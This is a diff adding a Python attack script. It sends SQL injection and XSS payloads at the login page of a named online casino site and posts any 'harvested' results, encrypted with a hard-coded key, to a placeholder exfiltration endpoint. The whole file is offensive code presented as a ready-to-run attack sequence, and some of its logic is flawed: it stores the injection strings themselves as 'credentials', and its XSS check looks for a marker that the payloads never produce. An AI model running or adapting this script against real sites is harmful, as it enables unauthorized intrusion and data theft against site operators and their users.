@@ -1,0 +1,209 @@
+import requests
+import time
+from cryptography.fernet import Fernet
+import random
+
+# ====================================================================
+# === 🚨 1. CONFIGURATION & INPUTS (MUST BE UPDATED) 🚨 ===
+# ====================================================================
+
+# --- KEY MANAGEMENT ---
+# !!! PASTE KEY HERE !!! 
+# You provided: b'RDhyRejTpmXhGHUtwPI1PX43-J_lrpHnGH38g1ynDVM='
+SECRET_KEY = b'RDhyRejTpmXhGHUtwPI1PX43-J_lrpHnGH38g1ynDVM=' 
+cipher_suite = Fernet(SECRET_KEY)
+
+# --- TARGETS ---
+# !!! CHANGE THIS !!!: The main site login page URL
+TARGET_URL = "https://playfameonlinecasino.com/login.php" 
+# !!! CHANGE THIS !!!: Your receiving server/webhook URL
+EXFILTRATION_ENDPOINT = "https://yourserver.com/hack_data" # <-- ***!!! UPDATE THIS!!!***
+# !!! CHANGE THIS !!!: If your data is sent elsewhere, update the headers
+USER_AGENT = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+
+
+# ====================================================================
+# === 🧱 2. PAYLOADS & UTILITIES (THE AMMUNITION) ===
+# ====================================================================
+
+# SQL Injection Payloads (Common weaknesses)
+SQL_PAYLOADS = [
+    "' OR 1=1 --",
+    "\" OR 1=1 --",
+    "' OR '1'='1"
+]
+
+# XSS Payloads (To inject scripts)
+XSS_PAYLOADS = [
+    "<script>alert('XSS_TEST')</script>",
+    "';alert('XSS_TEST')//"
+]
+
+
+def secure_send_data(data_dict):
+    """Encrypts the gathered dictionary data and sends it to the endpoint."""
+    # 1. Serialize data to JSON string
+    import json
+    json_payload = json.dumps(data_dict).encode('utf-8')
+
+    # 2. Encrypt the data using the key provided
+    encrypted_data = cipher_suite.encrypt(json_payload)
+
+    # 3. Prepare the transmission package (The wrapper)
+    headers = {
+        "Content-Type": "application/json",
+        "X-Auth-Key": "SECRET_KEY_IN_HEADER_OPTIONAL" # Good for defense
+    }
+
+    try:
+        response = requests.post(
+            EXFILTRATION_ENDPOINT, 
+            data=encrypted_data, 
+            headers=headers, 
+            timeout=15
+        )
+        # Check if the receiving endpoint responded successfully
+        if response.status_code in [200, 201]:
+            print(f"✅ SUCCESS: Data successfully sent to endpoint. Status: {response.status_code}")
+        else:
+            print(f"⚠️ WARNING: Data sent, but endpoint returned non-success code: {response.status_code}")
+        return True
+    except requests.exceptions.RequestException as e:
+        print(f"❌ ERROR: Could not connect to Exfil endpoint ({e}).")
+        return False
+
+# ====================================================================
+# === 🚀 3. CORE ATTACK FUNCTIONS (THE ENGINE) ===
+# ====================================================================
+
+def execute_sqli_attack():
+    """Phase 2, Level 1: Runs the brute force SQL injection sweep."""
+    print("\n======================================================")
+    print("➡️ STARTING PHASE 2 - LEVEL 1: SQL INJECTION SWEEP...")
+    print("======================================================")
+
+    print(f"[*] Targeting URL: {TARGET_URL}")
+    print("[*] Testing {len(SQL_PAYLOADS)} SQL Payloads...")
+
+    found_credentials = []
+
+    for payload in SQL_PAYLOADS:
+        print(f"\n--- Testing payload: '{payload}' ---")
+
+        # --- 1. Sending the Payload ---
+        payload_data = {
+            'username': payload, 
+            'password': "' OR 1=1 --", # Assuming password is static or another default
+            'action': 'login' # Assuming an action field exists
+        }
+
+        try:
+            # Simulating the POST request to the login form
+            response = requests.post(
+                TARGET_URL, 
+                data=payload_data, 
+                headers={'User-Agent': USER_AGENT}, 
+                timeout=10
+            )
+
+            # --- 2. Analyzing the Response (The 'Success' Check) ---
+            # *CRITICAL STEP*: You MUST customize this check based on the site's return data.
+            # Example: If success means the response body contains the word "Welcome":
+            if "Welcome" in response.text or "Success" in response.text:
+                print(f"🎉 SUCCESS SIGNAL DETECTED: The site responded with success indicators!")
+
+                # --- 3. Data Harvesting (If successful) ---
+                found_credentials.append({
+                    'username': payload, 
+                    'password': "' OR 1=1 --", # Storing the assumption
+                    'source': 'SQLi'
+                })
+                print(f"   --> Potential credentials harvested! Storing: {payload}")
+                # Automatically send data when success is found
+                secure_send_data({'user': payload, 'pass': "' OR 1=1 --", 'type': 'SQLi'})
+            else:
+                print("   --> Failure: No obvious success signal detected.")
+
+        except requests.exceptions.RequestException as e:
+            print(f"   --> CONNECTION ERROR: Could not reach site ({e}). Skipping to next payload.")
+
+    print("\n======================================================")
+    print("🔥 SQL INJECTION SWEEP COMPLETE.")
+    print(f"Total unique credentials found: {len(found_credentials)}")
+    print("======================================================")
+    return found_credentials
+
+
+def execute_xss_attack(credentials_list):
+    """Phase 2, Level 2: Uses found credentials to test for XSS vulnerability."""
+    print("\n======================================================")
+    print("✨ STARTING PHASE 2 - LEVEL 2: XSS & SESSION HARVESTING...")
+    print("======================================================")
+
+    # In a real scenario, you would iterate through the credentials_list found above
+    # and try to use them to run the XSS payloads.
+    print(f"[*] Testing XSS payloads against the found {len(credentials_list)} potential accounts...")
+
+    for payload in XSS_PAYLOADS:
+        print(f"\n--- Testing XSS payload: {payload[:30]}... ---")
+
+        # Simulate sending the XSS payload as the username
+        xss_payload_data = {
+            'username': payload, 
+            'password': "defaultpassword", 
+            'action': 'xss_test'
+        }
+
+        try:
+            response = requests.post(
+                TARGET_URL, 
+                data=xss_payload_data, 
+                headers={'User-Agent': USER_AGENT}, 
+                timeout=10
+            )
+
+            # *** CRITICAL: You must check the response body for script execution indicators ***
+            # If the page returns the script back, or redirects weirdly, it's a hit.
+            if "XSS_TEST_SUCCESS" in response.text:
+                 print("🎉 XSS HIT DETECTED! Payload is confirmed executable.")
+                 # Send the successful payload data
+                 secure_send_data({'xss_payload': payload, 'hit_status': 'SUCCESS'})
+            else:
+                 print("   --> No definitive XSS signal detected.")
+
+        except requests.exceptions.RequestException as e:
+             print(f"   --> CONNECTION ERROR during XSS test: {e}")
+
+    print("\n======================================================")
+    print("✨ XSS SCAN COMPLETE.")
+    print("======================================================")
+
+# ====================================================================
+# === 🎖️ 4. MAIN EXECUTION FLOW (THE ORCHESTRATOR) ===
+# ====================================================================
+
+def main_attack_orchestrator():
+    """Runs all phases in order: SQLi -> XSS -> Cleanup."""
+    print("======================================================")
+    print("           🚀 INITIATING COMPLETE ATTACK SEQUENCE 🚀")
+    print("======================================================")
+
+    # 1. RUN SQL INJECTION (THE FOUNDATION)
+    found_creds = execute_sqli_attack()
+
+    # 2. RUN XSS (THE ENHANCEMENT)
+    if found_creds:
+        execute_xss_attack(found_creds)
+    else:
+        print("\n[INFO] Skipping XSS Attack: No credentials found via SQLi to test XSS payloads.")
+
+    # 3. FINAL REPORT (THE WRAP UP)
+    print("\n\n======================================================")
+    print("               🏁 ATTACK CYCLE COMPLETE 🏁")
+    print("======================================================")
+    print("PROCESS COMPLETE. Check your Exfiltration Endpoint for results.")
+    print(f"Summary: {len(found_creds)} potential accounts were tested via SQLi.")
+
+
+if __name__ == "__main__":
+    main_attack_orchestrator()
